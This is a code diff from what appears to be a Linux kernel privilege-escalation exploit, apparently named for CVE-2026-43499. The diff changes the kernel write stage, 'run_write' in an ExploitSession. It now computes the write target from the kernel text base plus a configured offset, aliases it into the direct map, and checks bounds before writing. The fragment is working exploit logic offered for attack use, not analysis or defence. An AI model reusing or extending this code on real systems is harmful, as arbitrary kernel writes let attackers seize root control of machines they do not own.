@@ -62,7 +62,7 @@ namespace lsprivilege::session::backend {
     StageResult Cve2026_43499Policy::run_write(ExploitSession &session,
                                                const profile::kernel_offsets &decoded) {
         const config::WriteSpec spec = config::runtime_config_snapshot().write;
-        if (!spec.enabled || spec.image_addr == 0) {
+        if (!spec.enabled || spec.target_offset == 0) {
             pr_error("missing kernel write target\n");
             return StageResult::Failed;
         }
@@ -70,10 +70,11 @@ namespace lsprivilege::session::backend {
             return StageResult::Failed;
         }
 
-        const uintptr_t target =
-                session.addresses.data_alias(static_cast<uintptr_t>(spec.image_addr));
-        pr_info("write target image=0x%016llx alias=0x%016zx leaf=%d\n",
-                static_cast<unsigned long long>(spec.image_addr), target,
+        const uintptr_t image = kernel::KIMAGE_TEXT_BASE +
+                                static_cast<uintptr_t>(spec.target_offset);
+        const uintptr_t target = session.addresses.data_alias(image);
+        pr_info("write target=0x%016zx image=0x%016zx offset=0x%llx leaf=%d\n",
+                target, image, static_cast<unsigned long long>(spec.target_offset),
                 spec.leaf ? 1 : 0);
         if (!attack::in_direct_map(target)) {
             pr_warning("target is outside the kernel address bound, not attempting\n");
